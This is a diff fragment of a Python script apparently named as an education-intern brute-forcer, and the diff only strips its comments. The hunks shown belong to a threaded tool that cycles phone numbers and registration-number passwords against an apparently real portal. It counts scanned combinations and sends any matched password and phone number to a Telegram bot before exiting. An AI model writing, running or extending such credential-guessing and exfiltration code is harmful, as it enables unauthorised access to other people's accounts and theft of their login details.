@@ -1,5 +1,4 @@
-# language: Python, file: edu_intern_final_brute.py
-# Dependencies: requests
+
 
 import requests
 import concurrent.futures
@@ -8,12 +7,12 @@ import os
 import time
 from requests.exceptions import ConnectionError, Timeout, RequestException
 
-# --- TELEGRAM CONFIG (Optional) ---
+
 BOT_TOKEN = "YOUR_BOT_TOKEN_HERE" 
 CHAT_ID = "YOUR_CHAT_ID_HERE"
-# -----------------------------------
 
-# Colors for Terminal
+
+
 C_GREEN = '\033[92m'
 C_RED = '\033[91m'
 C_YELLOW = '\033[93m'
@@ -75,7 +74,7 @@ def check_number(phone, reg_no):
             
             total_scanned += 1
 
-            # Screen clear every 1000 scans
+  
             if total_scanned % 1000 == 0:
                 os.system('cls' if os.name == 'nt' else 'clear')
                 print(f"{C_PURPLE}{'='*60}")
@@ -96,7 +95,7 @@ def check_number(phone, reg_no):
                     send_telegram_msg(f"MATCH FOUND!\nPassword: {reg_no}\nPhone: {phone}")
                     os._exit(0)
             else:
-                # Colored output for normal checks
+            
                 print(f"{C_CYAN}[{total_scanned}/{total_combos}]{C_RESET} {C_YELLOW}Group: {current_group}{C_RESET} | {C_BOLD}Checked:{C_RESET} {phone} - {C_RED}Status: {r.status_code}{C_RESET}", flush=True)
             
             return True
@@ -156,7 +155,6 @@ def start_scan(reg_no, last4, threads):
 if __name__ == "__main__":
     os.system('cls' if os.name == 'nt' else 'clear')
     
-    # Hacker Style ASCII Art
     print(f"{C_GREEN}{C_BOLD}")
     print("  _____ _____  _    _   _______ _____ _______ _____  ")
     print(" |  ___|  _  || |  | | |__   __|  ___|__   __|  __ \\ ")
